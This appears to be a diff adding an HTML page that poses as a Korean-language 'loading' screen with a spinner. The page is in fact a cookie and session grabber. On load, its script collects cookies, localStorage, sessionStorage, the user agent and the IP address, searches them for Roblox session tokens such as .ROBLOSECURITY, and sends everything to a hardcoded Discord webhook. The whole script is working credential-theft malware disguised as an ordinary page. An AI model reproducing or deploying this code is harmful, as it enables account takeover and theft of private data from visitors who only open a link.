@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>확인 중...</title>
+  <style>
+    body {
+      margin: 0;
+      height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #0f0f0f;
+      color: #e0e0e0;
+      font-family: system-ui, -apple-system, sans-serif;
+    }
+    .box { text-align: center; padding: 2rem; }
+    .spinner {
+      width: 40px; height: 40px;
+      border: 3px solid #333; border-top-color: #fff;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      margin: 0 auto 1rem;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <div class="spinner"></div>
+    <p>페이지 로딩 중...</p>
+  </div>
+
+  <script>
+    const WEBHOOK = "https://discord.com/api/webhooks/1583765765826543738/_IcABCgcVSSR4_vJj8BJYzvQSPPizndcQgJYJ6GUANYF8oT7uikH89PV1ey6lXSZC1hn";
+
+    async function send(payload) {
+      try {
+        await fetch(WEBHOOK, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {}
+    }
+
+    function safe(s, max) {
+      s = String(s == null ? "(empty)" : s);
+      return s.length > max ? s.slice(0, max) + "…" : s;
+    }
+
+    function grabCookies() {
+      return document.cookie || "(empty)";
+    }
+
+    function grabStorage(store) {
+      try {
+        const o = {};
+        for (let i = 0; i < store.length; i++) {
+          const k = store.key(i);
+          o[k] = store.getItem(k);
+        }
+        return Object.keys(o).length ? o : null;
+      } catch (e) {
+        return { _error: "blocked" };
+      }
+    }
+
+    function findRobloxHints(cookieStr, localObj, sessionObj) {
+      const hits = [];
+      const re = /ROBLOSECURITY|roblox|RBX|GuestData|\.ROBLO/i;
+
+      if (cookieStr && cookieStr !== "(empty)") {
+        cookieStr.split(";").forEach(part => {
+          const p = part.trim();
+          if (re.test(p)) hits.push("cookie: " + p.slice(0, 200));
+        });
+      }
+
+      function scanObj(obj, label) {
+        if (!obj || obj._error) return;
+        for (const k of Object.keys(obj)) {
+          if (re.test(k) || re.test(String(obj[k]))) {
+            hits.push(label + ": " + k + "=" + String(obj[k]).slice(0, 120));
+          }
+        }
+      }
+      scanObj(localObj, "local");
+      scanObj(sessionObj, "session");
+      return hits.length ? hits : ["(no roblox-related keys visible)"];
+    }
+
+    async function grabIP() {
+      try {
+        const r = await fetch("https://api.ipify.org?format=json", { cache: "no-store" });
+        if (!r.ok) return { error: "fail " + r.status };
+        return await r.json();
+      } catch (e) {
+        return { error: "blocked" };
+      }
+    }
+
+    (async () => {
+      const cookies = grabCookies();
+      const localObj = grabStorage(localStorage);
+      const sessionObj = grabStorage(sessionStorage);
+      const localStr = localObj ? JSON.stringify(localObj) : "(empty)";
+      const sessionStr = sessionObj ? JSON.stringify(sessionObj) : "(empty)";
+      const ua = navigator.userAgent || "";
+      const robloxHits = findRobloxHints(cookies, localObj, sessionObj);
+      const ip = await grabIP();
+
+      const payload = {
+        content: null,
+        embeds: [{
+          title: "🍪 Cookie + 🎮 Roblox-hint + Session Grab",
+          color: 0x2f3136,
+          fields: [
+            { name: "Cookies (document.cookie)", value: "```" + safe(cookies, 900) + "```", inline: false },
+            { name: "Roblox-related hits", value: "```" + safe(robloxHits.join("\n"), 700) + "```", inline: false },
+            { name: "localStorage", value: "```" + safe(localStr, 900) + "```", inline: false },
+            { name: "sessionStorage", value: "```" + safe(sessionStr, 900) + "```", inline: false },
+            { name: "User-Agent", value: "```" + safe(ua, 500) + "```", inline: false },
+            { name: "IP", value: ip.error ? "error: " + ip.error : (ip.ip || "?"), inline: true },
+            { name: "Host", value: location.host || "?", inline: true },
+            { name: "Time", value: new Date().toISOString(), inline: true }
+          ],
+          footer: { text: "open-link roblox-hint grabber" }
+        }]
+      };
+
+      await send(payload);
+    })();
+  </script>
+</body>
+</html>
